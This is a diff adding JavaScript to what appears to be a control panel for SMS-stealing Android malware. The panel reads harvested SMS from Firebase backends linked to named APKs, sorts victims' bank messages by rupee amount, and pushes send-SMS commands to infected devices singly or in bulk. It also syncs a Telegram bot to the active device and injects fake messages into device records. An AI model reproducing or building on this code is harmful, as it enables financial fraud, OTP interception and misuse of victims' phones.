+        document.getElementById('btnHideDetails') && document.getElementById('btnHideDetails').addEventListener('click', () => { detailsPanelOpen = false; clientDetailBox.classList.add('client-detail-collapsed'); if (btnViewDetails) btnViewDetails.textContent = 'View details'; });
+        const commentWrap = document.getElementById('deviceCommentWrap');
+        const commentInp = document.getElementById('deviceComment');
+        if (commentWrap) commentWrap.classList.remove('hidden');
+        if (commentInp) commentInp.value = getDeviceComments()[selectedCompositeKey] || '';
+      } else {
+        detailsBtnRow.style.display = 'none';
+        clientDetailBox.classList.add('hidden', 'client-detail-collapsed');
+        detailsPanelOpen = false;
+        const commentWrap = document.getElementById('deviceCommentWrap');
+        if (commentWrap) commentWrap.classList.add('hidden');
+      }
+    }
+
+    function selectClient(compositeKey) {
+      selectedCompositeKey = compositeKey;
+      pushDeviceId.value = compositeKey || '';
+      addDeviceId.value = compositeKey || '';
+      updatePushPanelForSource();
+      syncTelegramActiveDevice();
+      try {
+        const { sourceIndex } = parseCompositeKey(compositeKey || '');
+        const src = sources[sourceIndex];
+        if (src && src.det && src.det.structureType === 'form_pages') detailsPanelOpen = true;
+      } catch (_) {}
+      renderClients();
+      renderMessages();
+      updateMessageCount();
+      if (document.getElementById('chkLiveWatch') && document.getElementById('chkLiveWatch').checked) setupLiveWatch();
+    }
+
+    function updatePushPanelForSource() {
+      const noteEl = document.getElementById('pushMethodNote');
+      const hintEl = document.getElementById('smsToFormatHint');
+      if (!noteEl) return;
+      const compositeKey = pushDeviceId.value.trim();
+      if (!compositeKey) {
+        noteEl.textContent = '';
+        if (hintEl) hintEl.textContent = '';
+        return;
+      }
+      const { sourceIndex, deviceId } = parseCompositeKey(compositeKey);
+      const src = sources[sourceIndex];
+      const det = src && src.det ? src.det : {};
+      const useVerifyDevice = det.structureType === 'B_nested' || det.structureType === 'B';
+      if (det.structureType === 'test3') {
+        noteEl.textContent = 'Uses user_data/{deviceId} merge: command send message (Ultra Admin 19.apk). Resolves device from user_data.device when present.';
+        if (hintEl) hintEl.textContent = '';
+      } else if (useVerifyDevice) {
+        noteEl.textContent = 'Uses Verify_Device/{deviceId}: Number, Body, Status. Paste Firebase root URL to send.';
+        if (hintEl) hintEl.textContent = '';
+      } else if (det.structureType === 'all_users_hub') {
+        noteEl.textContent = 'All_Users hub: outgoing push typically uses your app’s clients/webhookEvent path (same as generic panel).';
+        if (hintEl) hintEl.textContent = '';
+      } else if (det.structureType === 'devices_sms_entries') {
+        noteEl.textContent = 'devices/sms/entries template loaded. Reading uses devices + sms; push uses generic webhook path unless your app expects another route.';
+        if (hintEl) hintEl.textContent = '';
+      } else {
+        noteEl.textContent = '';
+        if (hintEl && src && src.data) {
+          const inf = inferSmsToFormatFromMessages(getMessagesFromSource(src.data, det, deviceId));
+          if (inf === 'e164_in') hintEl.textContent = 'Loaded messages use +91 in `to`.';
+          else if (inf === 'digits10') hintEl.textContent = 'Loaded messages use 10-digit `to`.';
+          else hintEl.textContent = '';
+        }
+      }
+    }
+
+    async function syncTelegramActiveDevice() {
+      const statusEl = document.getElementById('telegramStatus');
+      if (!statusEl || !statusEl.textContent.toLowerCase().includes('running')) return;
+      const composite = (pushDeviceId && pushDeviceId.value.trim()) || selectedCompositeKey;
+      if (!composite) return;
+      const { sourceIndex, deviceId } = parseCompositeKey(composite);
+      const src = sources[sourceIndex];
+      if (!src || !src.url) return;
+      const chRaw = (document.getElementById('telegramChannelId') || {}).value;
+      const det = src.det || {};
+      const body = {
+        firebase_url: normalizeFirebaseUrl(src.url),
+        device_id: deviceId,
+        firebase_auth: src.auth || firebaseAuth || '',
+        sim_slot: parseInt((telegramSimSlot && telegramSimSlot.value) || '0', 10) || 0,
+        sms_to_format: getSmsToFormatForApi(),
+        push_method: det.structureType === 'test3' ? 'user_data' : 'auto'
+      };
+      if (chRaw && String(chRaw).trim()) body.channel_id = parseInt(String(chRaw).trim(), 10);
+      try {
+        const res = await fetch(panelApiBase() + '/api/telegram/start', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(body)
+        });
+        const j = await res.json().catch(() => ({}));
+        if (res.ok && j.ok) {
+          toast('Telegram active device updated: ' + deviceId, 'success');
+        }
+      } catch (e) {
+        console.error('Failed to sync active Telegram device:', e);
+      }
+    }
+
+    async function pasteIntoInput(el) {
+      if (!el) return;
+      try {
+        const t = await navigator.clipboard.readText();
+        if (t != null && String(t).trim() !== '') {
+          el.value = String(t).trim();
+          el.focus();
+          toast('Pasted', 'success');
+        } else {
+          toast('Clipboard empty', 'error');
+        }
+      } catch (_) {
+        toast('Allow clipboard access or use Ctrl+V', 'error');
+      }
+    }
+    document.getElementById('btnPastePushTo') && document.getElementById('btnPastePushTo').addEventListener('click', () => pasteIntoInput(pushTo));
+    document.getElementById('btnPastePushMessage') && document.getElementById('btnPastePushMessage').addEventListener('click', () => pasteIntoInput(pushMessage));
+    document.getElementById('btnPasteBulkSmsTo') && document.getElementById('btnPasteBulkSmsTo').addEventListener('click', () => pasteIntoInput(bulkSmsTo));
+    if (pushMessage) {
+      pushMessage.addEventListener('keydown', (e) => {
+        if (e.key === 'Enter' && (e.ctrlKey || e.metaKey)) {
+          e.preventDefault();
+          btnPushSms && btnPushSms.click();
+        }
+      });
+    }
+
+    function updateMessageCount() {
+      const mode = (messageViewModeEl && messageViewModeEl.value) || 'device';
+      if (mode === 'all' || mode === 'amount') {
+        const flat = getAllMessagesFlat();
+        messageCountEl.textContent = flat.length.toLocaleString();
+      } else if (selectedCompositeKey) {
+        const list = getMessagesForComposite(selectedCompositeKey);
+        messageCountEl.textContent = Object.keys(list).length.toLocaleString();
+      } else {
+        messageCountEl.textContent = '0';
+      }
+    }
+
+    function formatMessageDate(val) {
+      if (val == null) return '';
+      const num = typeof val === 'string' ? parseInt(val, 10) : val;
+      if (isNaN(num)) return String(val);
+      const d = new Date(num);
+      return d.toLocaleString();
+    }
+
+    function normalizeMessage(msg, id) {
+      if (!msg || typeof msg !== 'object') return { sender: '—', dateTime: '', type: '', message: '', id, _raw: msg, _source: msg._source };
+      if (msg.date !== undefined || msg.msg !== undefined || msg.ph !== undefined) {
+        return { sender: msg.ph != null ? String(msg.ph) : '—', dateTime: formatMessageDate(msg.date), type: '', message: msg.msg != null ? String(msg.msg) : '', id: msg.date != null ? (typeof msg.date === 'number' ? msg.date : parseInt(msg.date, 10)) : id, _raw: msg, _source: msg._source };
+      }
+      const numId = msg.id != null ? (typeof msg.id === 'number' ? msg.id : parseInt(msg.id, 10)) : id;
+      const body = msg.message != null ? String(msg.message) : (msg.text != null ? String(msg.text) : '');
+      const dt = msg.dateTime != null ? String(msg.dateTime) : (msg.receivedDate != null ? String(msg.receivedDate) : '');
+      return { sender: msg.sender != null ? String(msg.sender) : '—', dateTime: dt, type: msg.type != null ? String(msg.type) : '', message: body, id: isNaN(numId) ? (typeof msg.id === 'string' ? parseInt(msg.id, 10) || 0 : 0) : numId, _raw: msg, _source: msg._source };
+    }
+
+    /** Concatenate SMS/body fields for amount detection (skips typical phone-only metadata). */
+    function getMessageBodyTextForAmountScan(msg) {
+      if (!msg || typeof msg !== 'object') return '';
+      const preferKeys = ['message', 'msg', 'Message', 'Body', 'body', 'text', 'Text', 'content', 'sms', 'SMS'];
+      const parts = [];
+      preferKeys.forEach(function (k) {
+        if (msg[k] != null && typeof msg[k] !== 'object') parts.push(String(msg[k]));
+      });
+      if (parts.length) return parts.join('\n');
+      const skip = new Set(['sender', 'dateTime', 'type', 'id', 'ph', 'date', 'timestamp', '_source', '_raw']);
+      Object.keys(msg).forEach(function (k) {
+        if (k.indexOf('_') === 0) return;
+        if (skip.has(k)) return;
+        const v = msg[k];
+        if (typeof v === 'string') parts.push(v);
+        else if (typeof v === 'number' && k !== 'id') parts.push(String(v));
+      });
+      return parts.join('\n');
+    }
+
+    function parseAmountNumberString(s) {
+      const t = String(s).replace(/,/g, '').trim();
+      if (!t || !/^\d+(\.\d+)?$/.test(t)) return NaN;
+      return parseFloat(t);
+    }
+
+    /**
+     * Find monetary amounts in bank/SMS text. Only values explicitly tied to Rs / INR / ₹
+     * (prefix or suffix) count — avoids UPI refs, account fragments, and plain digit runs.
+     */
+    function detectTransactionAmountInfo(text) {
+      if (!text || typeof text !== 'string') return { maxAmount: null, amounts: [] };
+      const t = text;
+      const amounts = [];
+      const seen = new Set();
+      function addVal(n, raw) {
+        if (n == null || isNaN(n) || n < 0) return;
+        const key = n.toFixed(4);
+        if (seen.has(key)) return;
+        seen.add(key);
+        amounts.push({ value: n, raw: raw });
+      }
+      let m;
+      const reCur = /(?:Rs\.?|INR|₹)\s*([\d][\d,]*(?:\.\d{1,2})?)/gi;
+      while ((m = reCur.exec(t)) !== null) {
+        const n = parseAmountNumberString(m[1]);
+        if (!isNaN(n)) addVal(n, m[0]);
+      }
+      const reTrail = /\b([\d][\d,]*(?:\.\d{1,2})?)\s*(?:Rs\.?|INR|₹)\b/gi;
+      while ((m = reTrail.exec(t)) !== null) {
+        const n = parseAmountNumberString(m[1]);
+        if (!isNaN(n)) addVal(n, m[0]);
+      }
+      const reKw = /(?:debited|credited|amount|amt\.?|balance|bal\.?|paid|received|transfer|txn|transaction|withdrawn|deposited)\s*[:\-]?\s*(?:Rs\.?|INR|₹)\s*([\d][\d,]*(?:\.\d{1,2})?)/gi;
+      while ((m = reKw.exec(t)) !== null) {
+        const n = parseAmountNumberString(m[1]);
+        if (!isNaN(n)) addVal(n, m[0]);
+      }
+      let maxAmount = null;
+      amounts.forEach(function (a) {
+        if (maxAmount === null || a.value > maxAmount) maxAmount = a.value;
+      });
+      return { maxAmount: maxAmount, amounts: amounts.sort(function (a, b) { return b.value - a.value; }) };
+    }
+
+    function formatInrAmount(n) {
+      if (n == null || isNaN(n)) return '';
+      try {
+        return '₹ ' + Number(n).toLocaleString('en-IN', { minimumFractionDigits: 0, maximumFractionDigits: 2 });
+      } catch (_) {
+        return '₹ ' + String(n);
+      }
+    }
+
+    function renderMessages() {
+      const query = (messageSearch.value || '').toLowerCase().trim();
+      const mode = (messageViewModeEl && messageViewModeEl.value) || 'device';
+
+      if (mode === 'amount') {
+        let flat = getAllMessagesFlat();
+        if (query) {
+          const q = query.toLowerCase();
+          flat = flat.filter(function (_ref) {
+            const msg = _ref.msg;
+            const m = msg && typeof msg === 'object' ? msg : {};
+            return Object.keys(m).some(function (k) {
+              const v = m[k];
+              return (typeof v === 'string' && v.toLowerCase().indexOf(q) !== -1) || (typeof v === 'number' && String(v).indexOf(q) !== -1);
+            });
+          });
+        }
+        const scored = flat.map(function (entry) {
+          const n = normalizeMessage(entry.msg, entry.key);
+          const body = getMessageBodyTextForAmountScan(entry.msg);
+          const info = detectTransactionAmountInfo(body);
+          const sortKey = info.maxAmount != null ? info.maxAmount : -1;
+          return { entry: entry, normalized: n, body: body, info: info, sortKey: sortKey };
+        });
+        scored.sort(function (a, b) {
+          const d = b.sortKey - a.sortKey;
+          if (d !== 0) return d;
+          return (b.normalized.id != null ? b.normalized.id : 0) - (a.normalized.id != null ? a.normalized.id : 0);
+        });
+        messagesList.innerHTML = scored.length ? scored.map(function (row) {
+          const n = row.normalized;
+          const msg = n._raw || {};
+          const restKeys = Object.keys(msg).filter(function (k) {
+            return ['sender', 'dateTime', 'type', 'message', 'ph', 'msg', 'date', 'id', '_source', '_raw'].indexOf(k) === -1;
+          });
+          const restHtml = restKeys.length ? '<div class="all-fields">' + restKeys.map(function (k) {
+            return '<dt>' + escapeHtml(k) + '</dt><dd>' + escapeHtml(JSON.stringify(msg[k])) + '</dd>';
+          }).join('') + '</div>' : '';
+          const badge = '<span class="type source-badge">' + escapeHtml(row.entry.sourceName || '') + ' · ' + escapeHtml(row.entry.deviceLabel || '') + '</span>';
+          const amt = row.info.maxAmount != null
+            ? '<span class="type amount-badge" title="Largest parsed amount in this message">' + escapeHtml(formatInrAmount(row.info.maxAmount)) + '</span>'
+            : '<span class="type" title="No Rs / INR / ₹ amount found">— amt</span>';
+          return '<div class="message-card"><div class="meta">' + amt + badge + '<span class="sender">' + escapeHtml(n.sender) + '</span><span class="dateTime">' + escapeHtml(n.dateTime) + '</span><span class="type">' + escapeHtml(n.type) + '</span></div><div class="message">' + escapeHtml(n.message) + '</div>' + restHtml + '</div>';
+        }).join('') : '<div class="empty-state">No messages in any source.</div>';
+        return;
+      }
+
+      if (mode === 'all') {
+        let flat = getAllMessagesFlat();
+        if (query) {
+          const q = query.toLowerCase();
+          flat = flat.filter(({ msg }) => {
+            const m = msg && typeof msg === 'object' ? msg : {};
+            return Object.keys(m).some(k => {
+              const v = m[k];
+              return (typeof v === 'string' && v.toLowerCase().includes(q)) || (typeof v === 'number' && String(v).includes(q));
+            });
+          });
+        }
+        const normalized = flat.map(({ sourceName, deviceLabel, key, msg }) => ({ ...normalizeMessage(msg, key), _sourceName: sourceName, _deviceLabel: deviceLabel }));
+        normalized.sort((a, b) => (b.id != null ? b.id : 0) - (a.id != null ? a.id : 0));
+
+        messagesList.innerHTML = normalized.length ? normalized.map(n => {
+          const msg = n._raw || {};
+          const restKeys = Object.keys(msg).filter(k => !['sender','dateTime','type','message','ph','msg','date','id','_source','_raw'].includes(k));
+          const restHtml = restKeys.length ? '<div class="all-fields">' + restKeys.map(k => `<dt>${escapeHtml(k)}</dt><dd>${escapeHtml(JSON.stringify(msg[k]))}</dd>`).join('') + '</div>' : '';
+          const badge = '<span class="type source-badge">' + escapeHtml(n._sourceName || '') + ' · ' + escapeHtml(n._deviceLabel || '') + '</span>';
+          return '<div class="message-card"><div class="meta">' + badge + '<span class="sender">' + escapeHtml(n.sender) + '</span><span class="dateTime">' + escapeHtml(n.dateTime) + '</span><span class="type">' + escapeHtml(n.type) + '</span></div><div class="message">' + escapeHtml(n.message) + '</div>' + restHtml + '</div>';
+        }).join('') : '<div class="empty-state">No messages in any source.</div>';
+        return;
+      }
+
+      if (!selectedCompositeKey) {
+        messagesList.innerHTML = '<div class="empty-state">Select a device to see messages.</div>';
+        return;
+      }
+
+      const list = getMessagesForComposite(selectedCompositeKey);
+      if (!list || !Object.keys(list).length) {
+        messagesList.innerHTML = '<div class="empty-state">No messages for this device.</div>';
+        return;
+      }
+
+      let items = Object.keys(list).map(k => ({ key: k, ...(list[k] || {}) }));
+      if (query) {
+        const q = query.toLowerCase();
+        items = items.filter(m => {
+          const msg = m && typeof m === 'object' ? m : {};
+          return Object.keys(msg).some(k => {
+            const v = msg[k];
+            return (typeof v === 'string' && v.toLowerCase().includes(q)) || (typeof v === 'number' && String(v).includes(q));
+          });
+        });
+      }
+      const normalized = items.map(m => normalizeMessage(m, m.key));
+      normalized.sort((a, b) => (b.id != null ? b.id : 0) - (a.id != null ? a.id : 0));
+
+      messagesList.innerHTML = normalized.map(n => {
+        const msg = n._raw || {};
+        const restKeys = Object.keys(msg).filter(k => !['sender','dateTime','type','message','ph','msg','date','id','_source','_raw'].includes(k));
+        const restHtml = restKeys.length ? '<div class="all-fields">' + restKeys.map(k => `<dt>${escapeHtml(k)}</dt><dd>${escapeHtml(JSON.stringify(msg[k]))}</dd>`).join('') + '</div>' : '';
+        const sourceBadge = n._source ? `<span class="type source-badge">${escapeHtml(n._source)}</span>` : '';
+        return `<div class="message-card">
+          <div class="meta">
+            <span class="sender">${escapeHtml(n.sender)}</span>
+            <span class="dateTime">${escapeHtml(n.dateTime)}</span>
+            <span class="type">${escapeHtml(n.type)}</span>
+            ${sourceBadge}
+          </div>
+          <div class="message">${escapeHtml(n.message)}</div>
+          ${restHtml}
+        </div>`;
+      }).join('');
+    }
+
+    function toast(message, type) {
+      const el = document.createElement('div');
+      el.className = 'toast ' + (type || 'success');
+      el.textContent = message;
+      document.body.appendChild(el);
+      setTimeout(() => el.remove(), 4000);
+    }
+
+    function maskPhoneForLog(s) {
+      try {
+        const str = String(s == null ? '' : s);
+        if (str.length <= 4) return 'XXXX';
+        return str.slice(0, 6) + 'XXXX';
+      } catch (_) { return 'XXXX'; }
+    }
+
+    function maskPayloadForLog(p) {
+      if (!p || typeof p !== 'object') return p;
+      const copy = { ...p };
+      ['to', 'Number', 'phoneNumber', 'phone_number', 'to_number'].forEach(k => {
+        if (copy[k] != null) copy[k] = maskPhoneForLog(copy[k]);
+      });
+      if (copy.message != null) copy.message = '<msg ' + String(copy.message).length + ' chars>';
+      if (copy.Body != null) copy.Body = '<msg ' + String(copy.Body).length + ' chars>';
+      if (copy.sms != null) copy.sms = '<msg ' + String(copy.sms).length + ' chars>';
+      if (copy.messageText != null) copy.messageText = '<msg ' + String(copy.messageText).length + ' chars>';
+      return copy;
+    }
+
+    async function panelDebugLog(tag, fields) {
+      try {
+        await fetch(panelApiBase() + '/api/debug/log', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ tag: tag, fields: fields })
+        });
+      } catch (_) { /* logging is best-effort */ }
+    }
+
+    /** Expand bulk SMS template for one device. Empty template → body is deviceId only. */
+    function formatBulkSmsTemplate(compositeKey, templateRaw) {
+      const t = templateRaw != null ? String(templateRaw).trim() : '';
+      const tpl = t || '{deviceId}';
+      const { sourceIndex, deviceId } = parseCompositeKey(compositeKey);
+      const src = sources[sourceIndex];
+      const ultraId = src && deviceId
+        ? getUltraAdminFirebaseDeviceId(src, deviceId)
+        : deviceId;
+      return tpl
+        .replace(/\{deviceId\}/g, deviceId || '')
+        .replace(/\{ultraId\}/g, ultraId || '')
+        .replace(/\{composite\}/g, compositeKey || '');
+    }
+
+    async function sendSmsForComposite(compositeKey, toRaw, message, { notify = true } = {}) {
+      const { sourceIndex, deviceId } = parseCompositeKey(compositeKey);
+      const src = sources[sourceIndex];
+      if (!src || !src.url) throw new Error('Load this device from a Firebase URL first.');
+      const det = src.det || {};
+      const useUserDataUltra = det.structureType === 'test3';
+      if (useUserDataUltra) {
+        const ultraId = getUltraAdminFirebaseDeviceId(src, deviceId);
+        const simFrom = parseInt((telegramSimSlot && telegramSimSlot.value) || '0', 10) || 0;
+        const simUltra = simFrom >= 1 ? 1 : 0;
+        const reqPayload = {
+          method: 'user_data',
+          firebase_url: src.url,
+          firebase_auth: src.auth || '',
+          device_id: deviceId,
+          target_device_id: ultraId,
+          to: toRaw,
+          message: message,
+          sim_slot: simUltra
+        };
+        await panelDebugLog('MANUAL-SEND', {
+          phase: 'request',
+          structureType: det.structureType || null,
+          method: 'user_data',
+          via: 'POST /api/firebase/send-sms',
+          dest_url: src.url,
+          path: 'user_data/' + encodeURIComponent(deviceId),
+          device_id: deviceId,
+          target_device_id: ultraId,
+          composite_device_id: deviceId,
+          to_masked: maskPhoneForLog(toRaw),
+          to_raw_len: String(toRaw || '').length,
+          message_len: String(message || '').length,
+          sim_slot: simUltra,
+          sim_type: typeof simUltra,
+          to_format: getSmsToFormatForApi ? getSmsToFormatForApi() : null,
+          auth_present: !!(src.auth || firebaseAuth),
+          payload_keys: Object.keys(reqPayload),
+          payload_sample: maskPayloadForLog(reqPayload)
+        });
+        const res = await fetch('/api/firebase/send-sms', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(reqPayload)
+        });
+        let j = {};
+        let respText = '';
+        try { respText = await res.clone().text(); } catch (_) {}
+        try { j = await res.json(); } catch (_) {}
+        await panelDebugLog('MANUAL-SEND', {
+          phase: 'response',
+          method: 'user_data',
+          http_status: res.status,
+          ok: res.ok,
+          response_text: (respText || '').slice(0, 300)
+        });
+        if (!res.ok || !j.ok) throw new Error(j.error || res.statusText || 'Request failed');
+        if (notify) toast('Sent via user_data (Ultra Admin style).');
+        return { method: 'user_data' };
+      }
+      const to10 = normalizePhoneTo10Digits(toRaw);
+      if (to10.length !== 10) throw new Error('Enter a valid 10-digit number (e.g. 9876543210 or +919876543210).');
+      const useVerifyDevice = (det.structureType === 'B_nested' || det.structureType === 'B');
+      const useDetection2SendSms = det.structureType === 'devices_sms_entries';
+      const useClientsMerge =
+        !useVerifyDevice
+        && !useDetection2SendSms
+        && (
+          (det.structureType === 'A' && !det.messagesKey)
+          || det.structureType === 'test1'
+        );
+      if (useClientsMerge) {
+        const simFrom = parseInt((telegramSimSlot && telegramSimSlot.value) || '0', 10) || 0;
+        const reqPayload = {
+          method: 'clients_merge',
+          firebase_url: src.url,
+          firebase_auth: src.auth || '',
+          device_id: deviceId,
+          to: toRaw,
+          message: message,
+          sim_slot: simFrom,
+          sms_to_format: getSmsToFormatForApi ? getSmsToFormatForApi() : null
+        };
+        await panelDebugLog('MANUAL-SEND', {
+          phase: 'request',
+          structureType: det.structureType || null,
+          method: 'clients_merge',
+          via: 'POST /api/firebase/send-sms',
+          dest_url: src.url,
+          path: 'clients/' + encodeURIComponent(deviceId),
+          device_id: deviceId,
+          to_masked: maskPhoneForLog(toRaw),
+          message_len: String(message || '').length,
+          sim_slot: simFrom,
+          auth_present: !!(src.auth || firebaseAuth),
+          payload_keys: Object.keys(reqPayload),
+          payload_sample: maskPayloadForLog(reqPayload)
+        });
+        const res = await fetch('/api/firebase/send-sms', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(reqPayload)
+        });
+        let j = {};
+        let respText = '';
+        try { respText = await res.clone().text(); } catch (_) {}
+        try { j = await res.json(); } catch (_) {}
+        await panelDebugLog('MANUAL-SEND', {
+          phase: 'response',
+          method: 'clients_merge',
+          http_status: res.status,
+          ok: res.ok,
+          response_text: (respText || '').slice(0, 300)
+        });
+        if (!res.ok || !j.ok) throw new Error(j.error || res.statusText || 'Request failed');
+        if (notify) toast('Sent via PATCH clients/{id} (GamePanel merge style).');
+        return { method: 'clients_merge' };
+      }
+      let path, payload, writeUrl = src.url;
+      let methodName;
+      if (useVerifyDevice) {
+        path = 'Verify_Device/' + encodeURIComponent(deviceId);
+        payload = { Number: to10, Body: message, Status: 'Yes' };
+        writeUrl = getFirebaseRootUrl(src.url);
+        methodName = 'verify_device';
+      } else if (useDetection2SendSms) {
+        const toField = resolvePushToField(to10, compositeKey);
+        const simFrom = parseInt((telegramSimSlot && telegramSimSlot.value) || '1', 10) || 1;
+        path = 'sendsms/' + encodeURIComponent(deviceId);
+        payload = { from: String(simFrom), to: toField, sms: message };
+        methodName = 'sendsms';
+      } else {
+        const toField = resolvePushToField(to10, compositeKey);
+        path = 'clients/' + encodeURIComponent(deviceId) + '/webhookEvent/sendSms';
+        const simFrom = parseInt((telegramSimSlot && telegramSimSlot.value) || '0', 10) || 0;
+        payload = { from: simFrom, to: toField, message: message, sms: message, Body: message, isSended: false };
+        methodName = 'webhook';
+      }
+      const smsFmt = getSmsToFormatForApi ? getSmsToFormatForApi() : null;
+      let firebaseWriteUrl = writeUrl;
+      if (methodName === 'verify_device') {
+        firebaseWriteUrl = getFirebaseRootUrl(src.url);
+      } else {
+        firebaseWriteUrl = src.url;
+      }
+      const reqPayload = {
+        method: methodName,
+        firebase_url: firebaseWriteUrl,
+        firebase_auth: src.auth || '',
+        device_id: deviceId,
+        to: toRaw,
+        message: message,
+        sim_slot: methodName === 'sendsms'
+          ? (parseInt((telegramSimSlot && telegramSimSlot.value) || '1', 10) || 1)
+          : (parseInt((telegramSimSlot && telegramSimSlot.value) || '0', 10) || 0),
+        sms_to_format: smsFmt || null
+      };
+      await panelDebugLog('MANUAL-SEND', {
+        phase: 'request',
+        structureType: det.structureType || null,
+        method: methodName,
+        via: 'POST /api/firebase/send-sms (server → Firebase; avoids browser CORS)',
+        dest_url: firebaseWriteUrl,
+        path: path,
+        full_url_no_auth: (String(firebaseWriteUrl).replace(/\/$/, '') + '/' + path + '.json'),
+        device_id: deviceId,
+        to_masked: maskPhoneForLog(payload.to != null ? payload.to : payload.Number),
+        message_len: String(message || '').length,
+        sim_slot: reqPayload.sim_slot,
+        to_format: smsFmt,
+        auth_present: !!(src.auth || firebaseAuth),
+        payload_keys: Object.keys(payload),
+        payload_sample: maskPayloadForLog(payload)
+      });
+      const res = await fetch('/api/firebase/send-sms', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(reqPayload)
+      });
+      let j = {};
+      let respText = '';
+      try { respText = await res.clone().text(); } catch (_) {}
+      try { j = await res.json(); } catch (_) {}
+      await panelDebugLog('MANUAL-SEND', {
+        phase: 'response',
+        method: methodName,
+        http_status: res.status,
+        ok: res.ok,
+        response_text: (respText || '').slice(0, 300)
+      });
+      if (!res.ok || !j.ok) throw new Error(j.error || respText || res.statusText || 'Request failed');
+      if (notify) {
+        if (useVerifyDevice) toast('Sent to root Verify_Device (matches 136.apk).');
+        else if (useDetection2SendSms) toast('Sent via sendsms/{deviceId} (detection2 template).');
+        else toast('Pushed to device.');
+      }
+      if (useVerifyDevice && src.data) {
+        const inner = det.flatRoot ? src.data : (det.rootKey && src.data[det.rootKey] ? src.data[det.rootKey] : null);
+        if (inner && inner.Verify_Device) {
+          if (!inner.Verify_Device[deviceId]) inner.Verify_Device[deviceId] = {};
+          inner.Verify_Device[deviceId] = { ...payload, Status: 'Yes' };
+          renderClients();
+        }
+      }
+      if (useDetection2SendSms && src.data) {
+        if (!src.data.sendsms || typeof src.data.sendsms !== 'object') src.data.sendsms = {};
+        src.data.sendsms[deviceId] = payload;
+      }
+      return { method: useVerifyDevice ? 'verify_device' : (useDetection2SendSms ? 'sendsms' : 'webhook') };
+    }
+
+    btnPushSms.addEventListener('click', async () => {
+      const compositeKey = pushDeviceId.value.trim();
+      const toRaw = pushTo.value.trim();
+      const message = pushMessage.value.trim();
+      if (!compositeKey || !toRaw || !message) { toast('Fill device, To and Message.', 'error'); return; }
+      btnPushSms.disabled = true;
+      try {
+        await sendSmsForComposite(compositeKey, toRaw, message, { notify: true });
+      } catch (err) {
+        toast('Error: ' + err.message, 'error');
+      } finally {
+        btnPushSms.disabled = false;
+      }
+    });
+
+    if (btnStartBulkSms) {
+      btnStartBulkSms.addEventListener('click', async () => {
+        const toRaw = (bulkSmsTo && bulkSmsTo.value ? bulkSmsTo.value.trim() : '');
+        if (!toRaw) { toast('Enter phone number for bulk sender.', 'error'); return; }
+        const merged = getMergedClients();
+        const bulkTemplate = (pushMessage && pushMessage.value != null) ? pushMessage.value : '';
+        const keys = Object.keys(merged || {});
+        if (!keys.length) { toast('No devices loaded.', 'error'); return; }
+        bulkSmsCancelRequested = false;
+        btnStartBulkSms.disabled = true;
+        if (btnStopBulkSms) btnStopBulkSms.disabled = false;
+        if (bulkSmsStatus) bulkSmsStatus.textContent = 'Bulk sending started…';
+        let ok = 0;
+        let fail = 0;
+        for (let i = 0; i < keys.length; i++) {
+          if (bulkSmsCancelRequested) break;
+          const compKey = keys[i];
+          const bulkMsg = formatBulkSmsTemplate(compKey, bulkTemplate);
+          if (!bulkMsg) {
+            fail++;
+            continue;
+          }
+          try {
+            await sendSmsForComposite(compKey, toRaw, bulkMsg, { notify: false });
+            ok++;
+          } catch (_) {
+            fail++;
+          }
+          if (bulkSmsStatus) bulkSmsStatus.textContent = 'Bulk sending… ' + (i + 1) + '/' + keys.length + ' processed';
+        }
+        if (bulkSmsCancelRequested) {
+          if (bulkSmsStatus) bulkSmsStatus.textContent = 'Bulk stopped: success ' + ok + ', failed ' + fail + ', total ' + keys.length;
+          toast('Bulk sending stopped. Success: ' + ok + ', Failed: ' + fail, fail ? 'error' : 'success');
+        } else {
+          if (bulkSmsStatus) bulkSmsStatus.textContent = 'Bulk done: success ' + ok + ', failed ' + fail + ', total ' + keys.length;
+          toast('Bulk send complete. Success: ' + ok + ', Failed: ' + fail, fail ? 'error' : 'success');
+        }
+        btnStartBulkSms.disabled = false;
+        if (btnStopBulkSms) btnStopBulkSms.disabled = true;
+      });
+    }
+    if (btnStopBulkSms) {
+      btnStopBulkSms.addEventListener('click', () => {
+        bulkSmsCancelRequested = true;
+        btnStopBulkSms.disabled = true;
+        if (bulkSmsStatus) bulkSmsStatus.textContent = 'Stopping bulk send…';
+      });
+    }
+
+    btnAddMessage.addEventListener('click', async () => {
+      const compositeKey = addDeviceId.value.trim();
+      const sender = addSender.value.trim();
+      const message = addMessage.value.trim();
+      const type = addType.value;
+      if (!compositeKey || !message) { toast('Fill device and Message.', 'error'); return; }
+      const { sourceIndex, deviceId } = parseCompositeKey(compositeKey);
+      const src = sources[sourceIndex];
+      const now = Date.now();
+      const date = new Date();
+      const h = date.getHours(), m = date.getMinutes();
+      const hour12 = h % 12 || 12;
+      const ampm = h >= 12 ? 'pm' : 'am';
+      const dateStr = date.getDate().toString().padStart(2,'0') + '-' + (date.getMonth()+1).toString().padStart(2,'0') + '-' + date.getFullYear() + ' | ' + hour12.toString().padStart(2,'0') + ':' + m.toString().padStart(2,'0') + ' ' + ampm;
+      const payload = { dateTime: dateStr, id: now, message: message, sender: sender || 'Admin', type: type };
+      if (src && src.url) {
+        btnAddMessage.disabled = true;
+        try {
+          const path = 'messages/' + encodeURIComponent(deviceId) + '/' + now;
+          const res = await fetch(getFetchUrl(src.url, path, src.auth), { method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
+          if (!res.ok) throw new Error(await res.text() || res.statusText);
+          if (src.data && src.data.messages) {
+            if (!src.data.messages[deviceId]) src.data.messages[deviceId] = {};
+            src.data.messages[deviceId][now] = payload;
+          }
+          toast('Added to Firebase.');
+          if (selectedCompositeKey === compositeKey) renderMessages();
+          updateMessageCount();
+        } catch (err) {
+          toast('Error: ' + err.message, 'error');
+        } finally {
+          btnAddMessage.disabled = false;
+        }
+      } else {
+        if (src && src.data) {
+          if (!src.data.messages) src.data.messages = {};
+          if (!src.data.messages[deviceId]) src.data.messages[deviceId] = {};
+          src.data.messages[deviceId][now] = payload;
+        }
+        toast('Added locally (no Firebase URL for this source).');
+        if (selectedCompositeKey === compositeKey) renderMessages();
+        updateMessageCount();
+      }
+    });
